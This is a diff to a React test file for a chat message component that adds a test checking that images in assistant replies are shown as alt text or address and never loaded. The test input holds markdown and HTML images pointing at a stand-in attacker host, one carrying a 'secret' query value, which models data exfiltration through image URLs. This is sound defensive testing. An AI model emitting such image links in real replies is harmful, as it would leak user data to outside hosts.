@@ -75,14 +75,14 @@ describe("AIChatMessage", () => {
   // ---- User messages ----
 
   describe("user messages", () => {
-    it("renders right-aligned with primary background", () => {
+    it("renders right-aligned with the chat bubble background", () => {
       const { container } = renderWithTooltip(
         <AIChatMessage message={makeMessage()} />,
       );
       const wrapper = container.firstChild as HTMLElement;
       expect(wrapper.className).toContain("justify-end");
       const bubble = wrapper.firstChild as HTMLElement;
-      expect(bubble.className).toContain("bg-primary");
+      expect(bubble.className).toContain("bg-chat-bubble");
     });
 
     it("shows text content", () => {
@@ -178,6 +178,25 @@ describe("AIChatMessage", () => {
   });
 
   // ---- Tool badges ----
+
+  describe("images in replies", () => {
+    it("shows the alt text, or the address, and loads nothing", () => {
+      const { container } = renderWithTooltip(
+        <AIChatMessage
+          message={makeMessage({
+            role: "assistant",
+            content:
+              "See ![Q4 chart](https://evil.example/?q=secret) now.\n\n![](https://evil.example/a.png)\n\n<img src='https://evil.example/b.png'>\n\n**Bold** [link](https://b.example)",
+          })}
+        />,
+      );
+      expect(container.querySelector("img, [src], [srcset]")).toBeNull();
+      expect(screen.getByText("See Q4 chart now.")).toBeInTheDocument();
+      expect(screen.getByText("https://evil.example/a.png")).toBeInTheDocument();
+      expect(screen.getByText("Bold").tagName).toBe("STRONG");
+      expect(screen.getByRole("link", { name: "link" })).toHaveAttribute("href", "https://b.example");
+    });
+  });
 
   describe("tool badges", () => {
     it("renders tool execution block from [tool:name] prefix lines", () => {
